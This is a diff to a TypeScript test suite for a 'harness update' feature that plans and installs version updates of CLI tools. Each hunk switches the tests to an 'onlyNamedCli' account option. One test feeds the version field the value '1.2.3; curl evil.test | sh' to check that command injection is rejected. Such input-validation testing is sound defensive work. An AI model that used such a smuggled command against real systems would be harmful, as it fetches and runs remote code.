@@ -18,7 +18,7 @@ describe('harness update', () => {
       Effect.scoped(
         Effect.gen(function* () {
           const work = yield* workspace({ manual: ['opencode'] })
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const plan = yield* invoke(kernel, harnessUpdatePlan, { targetVersion: '2.1.400' }, work.env)
           const claude = plan.targets.find(each => each.provider === 'claude')
           assert.include(claude, { state: 'ready', manager: 'npm', targetVersion: '2.1.400', lockKey: work.prefix, installOwner: 'npm' })
@@ -46,7 +46,7 @@ describe('harness update', () => {
       Effect.scoped(
         Effect.gen(function* () {
           const work = yield* workspace()
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const plan = yield* invoke(kernel, harnessUpdatePlan, { providers: ['claude' as const], targetVersion: '2.1.400' }, work.env)
           const report = yield* invoke(kernel, harnessUpdate, { planId: plan.planId, confirm: true as const }, work.env)
           const [outcome] = report.outcomes
@@ -65,7 +65,7 @@ describe('harness update', () => {
       Effect.scoped(
         Effect.gen(function* () {
           const work = yield* workspace()
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const plan = yield* invoke(kernel, harnessUpdatePlan, { providers: ['claude' as const], targetVersion: '2.1.400' }, work.env)
           // Somebody upgraded the CLI by hand between the preview and the approval.
           yield* work.setVersion('claude', '2.1.500')
@@ -85,7 +85,7 @@ describe('harness update', () => {
       Effect.scoped(
         Effect.gen(function* () {
           const work = yield* workspace({ delayMs: 300 })
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const plan = yield* invoke(kernel, harnessUpdatePlan, { providers: ['claude' as const], targetVersion: '2.1.400' }, work.env)
           const run = { planId: plan.planId, confirm: true as const }
           const [first, second] = yield* Effect.all([invoke(kernel, harnessUpdate, run, work.env), invoke(kernel, harnessUpdate, run, work.env)], {
@@ -105,7 +105,7 @@ describe('harness update', () => {
       Effect.scoped(
         Effect.gen(function* () {
           const work = yield* workspace({ frozen: true })
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const plan = yield* invoke(kernel, harnessUpdatePlan, { providers: ['claude' as const], targetVersion: '2.1.400' }, work.env)
           const report = yield* invoke(kernel, harnessUpdate, { planId: plan.planId, confirm: true as const }, work.env)
           const [outcome] = report.outcomes
@@ -124,7 +124,7 @@ describe('harness update', () => {
         Effect.gen(function* () {
           const work = yield* workspace()
           const fs = yield* FileSystem.FileSystem
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const plan = yield* invoke(kernel, harnessUpdatePlan, { providers: ['claude' as const], targetVersion: '2.1.400' }, work.env)
           yield* fs.chmod(work.prefix, 0o555)
           const report = yield* invoke(kernel, harnessUpdate, { planId: plan.planId, confirm: true as const }, work.env)
@@ -144,7 +144,7 @@ describe('harness update', () => {
       Effect.scoped(
         Effect.gen(function* () {
           const work = yield* workspace()
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const badVersion = yield* Effect.exit(kernel.invokeEncoded('harness.updatePlan', { targetVersion: '1.2.3; curl evil.test | sh' }))
           assert.isTrue(Exit.isFailure(badVersion))
           // The provider field is a closed set: a shell fragment is not a provider at any surface.
@@ -162,7 +162,7 @@ describe('harness update', () => {
       Effect.scoped(
         Effect.gen(function* () {
           const work = yield* workspace({ install: ['claude', 'codex'], delayMs: 400 })
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const plan = yield* invoke(kernel, harnessUpdatePlan, { providers: ['claude' as const, 'codex' as const], targetVersion: '2.1.400' }, work.env)
           const fiber = yield* Effect.forkChild(invoke(kernel, harnessUpdate, { planId: plan.planId, confirm: true as const }, work.env))
           yield* work.waitFor(work.installerLog().pipe(Effect.map(lines => lines.length >= 1)))
@@ -181,7 +181,7 @@ describe('harness update', () => {
       Effect.scoped(
         Effect.gen(function* () {
           const work = yield* workspace()
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           // No planId to hand on: the call makes the plan, then runs the row it marked ready.
           const report = yield* invoke(kernel, harnessUpdateNow, { providers: ['claude' as const], targetVersion: '2.1.400', confirm: true as const }, work.env)
           assert.include(report.outcomes[0], { state: 'updated', verifiedVersion: '2.1.400', targetVersion: '2.1.400' })
@@ -200,7 +200,7 @@ describe('harness update', () => {
           const path = yield* Path.Path
           const fs = yield* FileSystem.FileSystem
           const work = yield* workspace()
-          const { kernel } = yield* accountsKernel({ accounts: { cli: {} } })
+          const { kernel } = yield* accountsKernel({ onlyNamedCli: true })
           const plan = yield* invoke(kernel, harnessUpdatePlan, { providers: ['claude' as const], targetVersion: '2.1.400' }, work.env)
           // From here on the fixture CLI writes a signal and waits, so its version read is still in flight.
           const trigger = path.join(work.root, 'release')
